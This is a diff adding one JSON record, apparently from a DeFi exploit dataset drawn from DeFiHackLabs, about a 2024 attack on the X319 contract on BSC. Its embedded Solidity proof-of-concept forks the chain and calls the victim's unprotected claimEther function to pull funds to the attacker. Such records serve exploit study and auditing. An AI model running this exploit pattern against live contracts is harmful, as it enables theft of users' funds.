@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20241101_x319",
+  "slug": "x319_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "X319",
+  "attack_date": "2024-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xedd632eaf3b57e100ae9142e8ed1641e5fd6b2c0",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 12.9k USD\n// Attacker : https://bscscan.com/address/0xe60329a82c5add1898ba273fc53835ac7e6fd5ca\n// Attack Contract : https://bscscan.com/address/0x54588267066ddbc6f8dcd724d88c25e2838b6374\n// Vulnerable Contract : https://bscscan.com/address/0xedd632eaf3b57e100ae9142e8ed1641e5fd6b2c0\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x679028cb0a5af35f57cbea120ec668a5caf72d74fcc6972adc7c75ef6c9a9092\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xedd632eaf3b57e100ae9142e8ed1641e5fd6b2c0\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1855263208124416377\n// Twitter Guy : https://x.com/TenArmorAlert/status/1855263208124416377\n// Hacking God : N/A\n\naddress constant addr1 = 0xedD632eAf3b57e100aE9142e8eD1641e5Fd6b2c0;\naddress constant addr2 = 0x54588267066dDBC6f8Dcd724D88C25e2838B6374;\naddress constant attacker = 0xE60329A82C5aDD1898bA273FC53835Ac7e6fD5cA;\n\ninterface IAddr1 {\n    function claimEther(address receiver, uint256 amount) external;\n}\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 43860720-1);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\n// 0x54588267066dDBC6f8Dcd724D88C25e2838B6374\ncontract AttackerC {\n    constructor() { IAddr1(addr1).claimEther(tx.origin, 2085 * 10**16); } \n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-11/X319_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1855263208124416377"
+    ]
+  }
+}
